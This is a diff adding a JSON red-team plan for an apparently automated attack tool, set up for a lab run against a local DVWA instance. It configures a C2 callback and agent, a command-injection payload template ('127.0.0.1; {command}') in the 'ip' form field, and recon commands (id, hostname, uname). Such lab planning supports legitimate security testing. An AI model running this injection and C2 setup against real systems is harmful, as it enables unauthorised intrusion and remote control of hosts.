@@ -1,0 +1,58 @@
+{
+  "schema": "kara.redteam-plan/v1",
+  "data_nature": "synthetic_lab",
+  "source": "kara-redteam-lab",
+  "reference": "digininja/DVWA command injection low.php",
+  "plan_id": "lab-dvwa-command-injection-20261223",
+  "targets": [
+    "http://127.0.0.1:18091"
+  ],
+  "c2": {
+    "bind_host": "0.0.0.0",
+    "callback_host": "host.docker.internal",
+    "port": 0,
+    "agent_kind": "go",
+    "agent_path": "/opt/kara-agent"
+  },
+  "initial_access": {
+    "kind": "http-command-injection",
+    "session_id": "www",
+    "session_role": "user",
+    "url": "http://127.0.0.1:18091/vulnerabilities/exec/",
+    "method": "POST",
+    "location": "form",
+    "param": "ip",
+    "form_extra": {
+      "Submit": "Submit"
+    },
+    "inject": "127.0.0.1; {command}"
+  },
+  "privilege_escalation": {
+    "kind": "none"
+  },
+  "lateral_movement": {
+    "kind": "none"
+  },
+  "persistence": {
+    "kind": "none"
+  },
+  "collection": [
+    {
+      "name": "id",
+      "session": "www",
+      "command": "id"
+    },
+    {
+      "name": "hostname",
+      "session": "www",
+      "command": "hostname"
+    },
+    {
+      "name": "kernel",
+      "session": "www",
+      "command": "uname -srm"
+    }
+  ],
+  "rollback": true,
+  "plan_sha256": "24f492fd3bd50bff4675fd434cf54849f4539be02ebb287b412c2254e85476a0"
+}
